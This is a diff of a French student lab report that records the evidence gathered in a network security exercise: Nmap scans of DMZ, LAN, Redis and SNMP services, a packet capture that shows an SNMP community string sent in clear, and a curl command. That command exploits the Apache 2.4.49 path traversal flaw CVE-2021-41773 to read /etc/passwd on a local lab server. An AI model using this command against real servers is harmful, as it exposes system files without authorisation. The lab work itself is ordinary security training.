@@ -76,6 +76,7 @@ Une version non identifiée ou une vulnérabilité non démontrée n'est pas à 
 
 ## Traces conservées
 
-- Sorties Nmap :
-- PCAP et paquet commenté :
-- Preuve pour Moodle : capture + commande + une phrase.
+- Sorties Nmap : ~/tp2-traces/scan-dmz.txt, scan-lan.txt, scan-redis.txt (copiées dans tp2/traces/ du dépôt). Host discovery (-sn), scans -sV des deux segments, scan Redis ciblé -p6379, scan UDP SNMP -p161, scripts NSE (-sC, redis-info).
+- PCAP et paquet commenté : ~/tp2-traces/reseau.pcapng. Paquet SNMP montrant `community = public` en clair (filtre `snmp`) ; paquet de scan SYN vers le port 445 (filtre `tcp.flags.syn==1`) : SYN 0x0002 de Kali, SYN-ACK 0x0012 en retour = port ouvert.
+- Preuve pour Moodle : capture de la lecture de /etc/passwd via la CVE-2021-41773. Commande : `curl -sS --path-as-is 'http://127.0.0.1:8080/icons/.%2e/.%2e/.%2e/.%2e/etc/passwd'`. Phrase : « Apache 2.4.49 mal configuré permet de lire un fichier hors de la racine web, mais pas d'obtenir un shell. »
+<img width="711" height="356" alt="Capture d&#39;écran 2026-12-12 190225" src="https://github.com/user-attachments/assets/fd3d5739-f40f-4011-a4f7-977fc31bef13" />
